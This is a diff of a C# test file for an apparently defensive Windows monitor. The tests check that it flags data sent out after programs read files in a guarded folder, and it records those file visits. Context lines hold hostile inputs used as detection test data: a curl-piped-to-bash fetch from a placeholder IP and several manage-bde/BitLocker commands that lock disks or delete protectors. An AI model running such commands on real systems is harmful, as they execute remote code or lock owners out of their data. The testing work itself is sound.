@@ -1535,6 +1535,57 @@ try
         Start(e, b, inner, $"\"{inner}\" -c \"curl http://203.0.113.6/other.sh | bash\"");
         Check("another dangerous command inside it is its own signal", count("command", Severity.Red) == 2);
     });
+    // --- What Explorer and the other allowed programs read in a guarded folder ---
+    signedBy[windows + @"\explorer.exe"] = "Microsoft Windows";
+    With((e, count) =>
+    {
+        const string box = @"D:\Box";
+        var real = Start(e, 0, windows + @"\explorer.exe");
+        var p = e.Find(real)!;
+        e.OnSend(real, Out1, 443, 500_000);
+        Check("what Explorer sent before does not count", count("guard", Severity.Red) + count("guard", Severity.Yellow) == 0);
+        e.Visited(p, box + @"\one.pdf", box);
+        e.Visited(p, box + @"\two.pdf", box);
+        e.Visited(p, box + @"\ONE.pdf", box);
+        e.OnSend(real, Out1, 443, 6_000);
+        Check("a few KB after reading are usual", count("guard", Severity.Yellow) == 0);
+        e.OnSend(real, Out2, 443, 30_000);
+        Check("more is a yellow signal, with the number of files", count("guard", Severity.Yellow) == 1 && ((string)last!["what"]!).Contains("2") && ((string)last["what"]!).Contains(Out2));
+        e.OnSend(real, Out2, 443, 40_000);
+        Check("one signal, not one for each packet", count("guard", Severity.Yellow) == 1 && count("guard", Severity.Red) == 0);
+        e.OnSend(real, Out2, 443, 40_000);
+        Check("a lot is a red one", count("guard", Severity.Red) == 1);
+        e.OnSend(real, "192.168.1.9", 445, 900_000);
+        p.VisitAt = DateTime.Now - EtwMonitor.AfterVisit - TimeSpan.FromMinutes(1);
+        e.OnSend(real, Out1, 443, 900_000);
+        Check("half an hour later it is no longer about these files", count("guard", Severity.Red) == 1);
+        e.Visited(p, box + @"\three.pdf", box);
+        Check("the next time is counted from the start", p.VisitFiles.Count == 1 && p.VisitSent.Count == 0 && p.VisitTold == null);
+
+        var editor = Start(e, 0, @"C:\Apps\editor.exe");
+        e.Visited(e.Find(editor)!, box + @"\one.pdf", box);
+        e.OnSend(editor, Out1, 443, 500_000);
+        Check("a program you allowed is noted and gives no such signal", count("guard", Severity.Red) == 1);
+
+        using var store = new Store(Path.Combine(temp, "visits.db"));
+        e.Visits.Save(store, now: true);
+        e.Visited(p, box + @"\one.pdf", box);
+        e.Visits.Save(store, now: true);
+        var seen = store.Visits(DateTime.Today, DateTime.Today);
+        Check("three files through Explorer, one through the editor, each once", seen.Count == 2 && seen.Single(v => v.Image.EndsWith("explorer.exe")).Files == 3 && seen.Single(v => v.Image.EndsWith("editor.exe")).Today == 1);
+
+        // Opened is not read; mapped into memory is.
+        e.Visits.Opened(70, p, box + @"\four.pdf", box);
+        Check("closed without reading", e.Visits.Closed(70, 700) == null && e.Visits.Read(70) == null);
+        e.Visits.Opened(71, p, box + @"\four.pdf", box);
+        Check("read once", e.Visits.Read(71) != null && e.Visits.Read(71) == null);
+        e.Visits.Opened(72, p, box + @"\four.pdf", box);
+        e.Visits.Mapped(p.Pid, 720);
+        Check("mapped is read too", e.Visits.Closed(72, 720) != null);
+        store.Clean(DateTime.Now.AddDays(GuardVisits.KeepDays + 2));
+        Check("old ones go", store.Visits(DateTime.Today.AddDays(-9), DateTime.Today).Count == 0);
+    });
+
     // --- A disk locked with Windows' own tool ---
     foreach (var bad in new[] { "manage-bde -on C: -RecoveryPassword", "\"C:\\Windows\\System32\\manage-bde.exe\" -protectors -delete D:", "manage-bde.exe -lock D: -ForceDismount", "cmd /c manage-bde -protectors -add C: -pw",
                  "manage-bde /changepassword D:", "powershell Enable-BitLocker -MountPoint C: -PasswordProtector", "powershell -c \"(Get-WmiObject Win32_EncryptableVolume).ProtectKeyWithPassphrase('a','b')\"" })
